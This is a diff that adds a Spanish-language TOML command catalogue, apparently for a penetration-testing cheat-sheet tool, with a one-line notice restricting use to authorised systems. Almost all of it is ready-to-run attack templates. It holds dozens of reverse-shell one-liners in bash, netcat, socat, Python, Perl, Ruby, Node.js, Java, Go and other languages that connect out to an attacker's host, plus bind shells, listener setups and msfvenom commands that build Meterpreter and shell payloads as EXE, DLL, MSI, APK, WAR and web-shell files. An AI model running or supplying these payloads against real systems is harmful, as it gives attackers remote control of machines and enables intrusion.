@@ -1,0 +1,346 @@
+# Shells inversas, escuchas y cargas de prueba de uso público. Solo para sistemas con autorización.
+
+[[comando]]
+nombre = "Bash -i"
+categoria = "Reverse shells"
+comando = '''{{shell:bash}} -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1'''
+
+[[comando]]
+nombre = "Bash 196"
+categoria = "Reverse shells"
+comando = '''0<&196;exec 196<>/dev/tcp/{{lhost}}/{{lport}}; {{shell:bash}} <&196 >&196 2>&196'''
+
+[[comando]]
+nombre = "Bash read line"
+categoria = "Reverse shells"
+comando = '''exec 5<>/dev/tcp/{{lhost}}/{{lport}};cat <&5 | while read line; do $line 2>&5 >&5; done'''
+
+[[comando]]
+nombre = "Bash 5"
+categoria = "Reverse shells"
+comando = '''{{shell:bash}} -i 5<> /dev/tcp/{{lhost}}/{{lport}} 0<&5 1>&5 2>&5'''
+
+[[comando]]
+nombre = "Bash UDP"
+categoria = "Reverse shells"
+comando = '''{{shell:bash}} -i >& /dev/udp/{{lhost}}/{{lport}} 0>&1'''
+
+[[comando]]
+nombre = "nc mkfifo"
+categoria = "Reverse shells"
+comando = '''rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{{shell:sh}} -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f'''
+
+[[comando]]
+nombre = "nc -e"
+categoria = "Reverse shells"
+comando = '''nc {{lhost}} {{lport}} -e {{shell:/bin/bash}}'''
+
+[[comando]]
+nombre = "nc -c"
+categoria = "Reverse shells"
+comando = '''nc -c {{shell:/bin/bash}} {{lhost}} {{lport}}'''
+
+[[comando]]
+nombre = "nc.exe -e"
+categoria = "Reverse shells"
+comando = '''nc.exe {{lhost}} {{lport}} -e {{shell:cmd.exe}}'''
+
+[[comando]]
+nombre = "BusyBox nc -e"
+categoria = "Reverse shells"
+comando = '''busybox nc {{lhost}} {{lport}} -e {{shell:/bin/sh}}'''
+
+[[comando]]
+nombre = "ncat -e"
+categoria = "Reverse shells"
+comando = '''ncat {{lhost}} {{lport}} -e {{shell:/bin/bash}}'''
+
+[[comando]]
+nombre = "ncat TLS"
+categoria = "Reverse shells"
+comando = '''ncat --ssl {{lhost}} {{lport}} -e {{shell:/bin/bash}}'''
+
+[[comando]]
+nombre = "ncat UDP"
+categoria = "Reverse shells"
+comando = '''rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{{shell:sh}} -i 2>&1|ncat -u {{lhost}} {{lport}} >/tmp/f'''
+
+[[comando]]
+nombre = "curl telnet"
+categoria = "Reverse shells"
+comando = '''C='curl -Ns telnet://{{lhost}}:{{lport}}'; $C </dev/null 2>&1 | {{shell:sh}} 2>&1 | $C >/dev/null'''
+
+[[comando]]
+nombre = "rcat"
+categoria = "Reverse shells"
+comando = '''rcat connect -s {{shell:/bin/bash}} {{lhost}} {{lport}}'''
+
+[[comando]]
+nombre = "telnet"
+categoria = "Reverse shells"
+comando = '''TF=$(mktemp -u);mkfifo $TF && telnet {{lhost}} {{lport}} 0<$TF | {{shell:sh}} 1>$TF'''
+
+[[comando]]
+nombre = "OpenSSL"
+categoria = "Reverse shells"
+comando = '''mkfifo /tmp/s; {{shell:/bin/sh}} -i < /tmp/s 2>&1 | openssl s_client -quiet -connect {{lhost}}:{{lport}} > /tmp/s; rm /tmp/s'''
+
+[[comando]]
+nombre = "socat"
+categoria = "Reverse shells"
+comando = '''socat TCP:{{lhost}}:{{lport}} EXEC:{{shell:/bin/bash}}'''
+
+[[comando]]
+nombre = "socat TTY"
+categoria = "Reverse shells"
+comando = '''socat TCP:{{lhost}}:{{lport}} EXEC:'{{shell:/bin/bash}}',pty,stderr,setsid,sigint,sane'''
+
+[[comando]]
+nombre = "zsh"
+categoria = "Reverse shells"
+comando = '''zsh -c 'zmodload zsh/net/tcp && ztcp {{lhost}} {{lport}} && zsh >&$REPLY 2>&$REPLY 0>&$REPLY''''
+
+[[comando]]
+nombre = "Python 3"
+categoria = "Reverse shells"
+comando = '''python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{{lhost}}",{{lport}}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["{{shell:/bin/sh}}","-i"])''''
+
+[[comando]]
+nombre = "Python 3 TTY"
+categoria = "Reverse shells"
+comando = '''python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("{{lhost}}",{{lport}}));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("{{shell:/bin/bash}}")''''
+
+[[comando]]
+nombre = "Python 3 env"
+categoria = "Reverse shells"
+comando = '''export RHOST="{{lhost}}";export RPORT={{lport}};python3 -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("{{shell:/bin/sh}}")''''
+
+[[comando]]
+nombre = "Python 2"
+categoria = "Reverse shells"
+comando = '''python2 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{{lhost}}",{{lport}}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn("{{shell:/bin/sh}}")''''
+
+[[comando]]
+nombre = "Perl"
+categoria = "Reverse shells"
+comando = '''perl -e 'use Socket;$i="{{lhost}}";$p={{lport}};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("{{shell:/bin/sh}} -i");};''''
+
+[[comando]]
+nombre = "Perl IO::Socket"
+categoria = "Reverse shells"
+comando = '''perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"{{lhost}}:{{lport}}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;''''
+
+[[comando]]
+nombre = "Ruby"
+categoria = "Reverse shells"
+comando = '''ruby -rsocket -e 'spawn("{{shell:sh}}",[:in,:out,:err]=>TCPSocket.new("{{lhost}}",{{lport}}))''''
+
+[[comando]]
+nombre = "Ruby fork"
+categoria = "Reverse shells"
+comando = '''ruby -rsocket -e 'exit if fork;c=TCPSocket.new("{{lhost}}","{{lport}}");loop{c.gets.chomp!;(exit! if $_=="exit");($_=~/cd (.+)/i?(Dir.chdir($1)):(IO.popen($_,?r){|io|c.print io.read}))rescue c.puts "failed: #{$_}"}''''
+
+[[comando]]
+nombre = "Node.js"
+categoria = "Reverse shells"
+comando = '''node -e 'require("child_process").exec("nc -e {{shell:/bin/sh}} {{lhost}} {{lport}}")''''
+
+[[comando]]
+nombre = "Node.js net"
+categoria = "Reverse shells"
+comando = '''(function(){var net=require("net"),cp=require("child_process"),sh=cp.spawn("{{shell:/bin/sh}}",[]);var client=new net.Socket();client.connect({{lport}},"{{lhost}}",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});return /a/;})();'''
+
+[[comando]]
+nombre = "Java"
+categoria = "Reverse shells"
+comando = '''Runtime r = Runtime.getRuntime(); Process p = r.exec(new String[]{"/bin/bash","-c","exec 5<>/dev/tcp/{{lhost}}/{{lport}};cat <&5 | while read line; do $line 2>&5 >&5; done"}); p.waitFor();'''
+
+[[comando]]
+nombre = "Groovy"
+categoria = "Reverse shells"
+comando = '''String host="{{lhost}}";int port={{lport}};String cmd="{{shell:/bin/bash}}";Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try{p.exitValue();break;}catch(Exception e){}};p.destroy();s.close();'''
+
+[[comando]]
+nombre = "Go"
+categoria = "Reverse shells"
+comando = '''echo 'package main;import"os/exec";import"net";func main(){c,_:=net.Dial("tcp","{{lhost}}:{{lport}}");cmd:=exec.Command("{{shell:sh}}");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go'''
+
+[[comando]]
+nombre = "Lua"
+categoria = "Reverse shells"
+comando = '''lua -e "require('socket');require('os');t=socket.tcp();t:connect('{{lhost}}','{{lport}}');os.execute('{{shell:sh}} -i <&3 >&3 2>&3');"'''
+
+[[comando]]
+nombre = "Awk"
+categoria = "Reverse shells"
+comando = '''awk 'BEGIN {s = "/inet/tcp/0/{{lhost}}/{{lport}}"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null'''
+
+[[comando]]
+nombre = "Tcl"
+categoria = "Reverse shells"
+comando = '''echo 'set s [socket {{lhost}} {{lport}}];while 42 { puts -nonewline $s "shell>";flush $s;gets $s c;set e "exec $c";if {![catch {set r [eval $e]} err]} { puts $s $r }; flush $s; }; close $s;' | tclsh'''
+
+[[comando]]
+nombre = "sqlite3"
+categoria = "Reverse shells"
+comando = '''sqlite3 /dev/null '.shell rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{{shell:sh}} -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f''''
+
+[[comando]]
+nombre = "Escuchar en el objetivo: nc -e"
+categoria = "Bind shells"
+comando = '''nc -lvnp {{puerto}} -e {{shell:/bin/bash}}'''
+
+[[comando]]
+nombre = "Escuchar en el objetivo: nc mkfifo"
+categoria = "Bind shells"
+comando = '''rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | {{shell:/bin/sh}} -i 2>&1 | nc -l 0.0.0.0 {{puerto}} > /tmp/f'''
+
+[[comando]]
+nombre = "Escuchar en el objetivo: socat TTY"
+categoria = "Bind shells"
+comando = '''socat TCP-LISTEN:{{puerto}},reuseaddr,fork EXEC:{{shell:/bin/bash}},pty,stderr,setsid,sigint,sane'''
+
+[[comando]]
+nombre = "Escuchar en el objetivo: Python 3"
+categoria = "Bind shells"
+comando = '''python3 -c 'import socket,subprocess;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",{{puerto}}));s.listen(1);c,a=s.accept();subprocess.call(["{{shell:/bin/sh}}","-i"],stdin=c,stdout=c,stderr=c)''''
+
+[[comando]]
+nombre = "Conectar a una shell que escucha"
+categoria = "Bind shells"
+comando = '''nc -nv {{ip}} {{puerto}}'''
+
+[[comando]]
+nombre = "nc con historial de teclas"
+categoria = "Escucha"
+comando = '''rlwrap -cAr nc -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "ncat"
+categoria = "Escucha"
+comando = '''ncat -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "ncat con TLS"
+categoria = "Escucha"
+comando = '''ncat --ssl -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "ncat por UDP"
+categoria = "Escucha"
+comando = '''ncat -u -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "OpenSSL con certificado propio"
+categoria = "Escucha"
+comando = '''openssl req -x509 -newkey rsa:2048 -keyout k.pem -out c.pem -days 30 -nodes -subj /CN=x; openssl s_server -quiet -key k.pem -cert c.pem -port {{lport}}'''
+
+[[comando]]
+nombre = "socat simple"
+categoria = "Escucha"
+comando = '''socat -d -d TCP-LISTEN:{{lport}} STDOUT'''
+
+[[comando]]
+nombre = "socat con TTY completa"
+categoria = "Escucha"
+comando = '''socat -d -d file:$(tty),raw,echo=0 TCP-LISTEN:{{lport}}'''
+
+[[comando]]
+nombre = "rustcat"
+categoria = "Escucha"
+comando = '''rcat listen -ib {{lport}}'''
+
+[[comando]]
+nombre = "pwncat-cs"
+categoria = "Escucha"
+comando = '''python3 -m pwncat -lp {{lport}}'''
+
+[[comando]]
+nombre = "Penelope"
+categoria = "Escucha"
+comando = '''penelope {{lport}}'''
+
+[[comando]]
+nombre = "ConPtyShell"
+categoria = "Escucha"
+comando = '''stty raw -echo; (stty size; cat) | nc -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "PowerCat"
+categoria = "Escucha"
+comando = '''powercat -l -p {{lport}}'''
+
+[[comando]]
+nombre = "Metasploit: multi/handler"
+categoria = "Escucha"
+comando = '''msfconsole -q -x "use multi/handler; set payload {{payload:linux/x64/shell_reverse_tcp}}; set lhost {{lhost}}; set lport {{lport}}; exploit"'''
+
+[[comando]]
+nombre = "Linux x64: shell ELF"
+categoria = "MSFVenom"
+comando = '''msfvenom -p linux/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f elf -o reverse.elf'''
+
+[[comando]]
+nombre = "Linux x64: Meterpreter ELF"
+categoria = "MSFVenom"
+comando = '''msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f elf -o reverse.elf'''
+
+[[comando]]
+nombre = "Windows x64: shell EXE"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f exe -o reverse.exe'''
+
+[[comando]]
+nombre = "Windows x64: Meterpreter EXE"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f exe -o reverse.exe'''
+
+[[comando]]
+nombre = "Windows x64: Meterpreter HTTPS"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/meterpreter/reverse_https LHOST={{lhost}} LPORT={{lport}} -f exe -o reverse.exe'''
+
+[[comando]]
+nombre = "Windows x64: biblioteca DLL"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f dll -o reverse.dll'''
+
+[[comando]]
+nombre = "Windows x64: instalador MSI"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f msi -o reverse.msi'''
+
+[[comando]]
+nombre = "macOS x64: shell Mach-O"
+categoria = "MSFVenom"
+comando = '''msfvenom -p osx/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f macho -o reverse.macho'''
+
+[[comando]]
+nombre = "PHP: Meterpreter"
+categoria = "MSFVenom"
+comando = '''msfvenom -p php/meterpreter_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f raw -o shell.php'''
+
+[[comando]]
+nombre = "Java: JSP"
+categoria = "MSFVenom"
+comando = '''msfvenom -p java/jsp_shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f raw -o shell.jsp'''
+
+[[comando]]
+nombre = "Java: WAR para Tomcat"
+categoria = "MSFVenom"
+comando = '''msfvenom -p java/jsp_shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f war -o shell.war'''
+
+[[comando]]
+nombre = "Windows: ASPX para IIS"
+categoria = "MSFVenom"
+comando = '''msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f aspx -o shell.aspx'''
+
+[[comando]]
+nombre = "Android: APK"
+categoria = "MSFVenom"
+comando = '''msfvenom -p android/meterpreter/reverse_tcp LHOST={{lhost}} LPORT={{lport}} -o prueba.apk'''
+
+[[comando]]
+nombre = "Python: shell"
+categoria = "MSFVenom"
+comando = '''msfvenom -p cmd/unix/reverse_python LHOST={{lhost}} LPORT={{lport}} -f raw'''
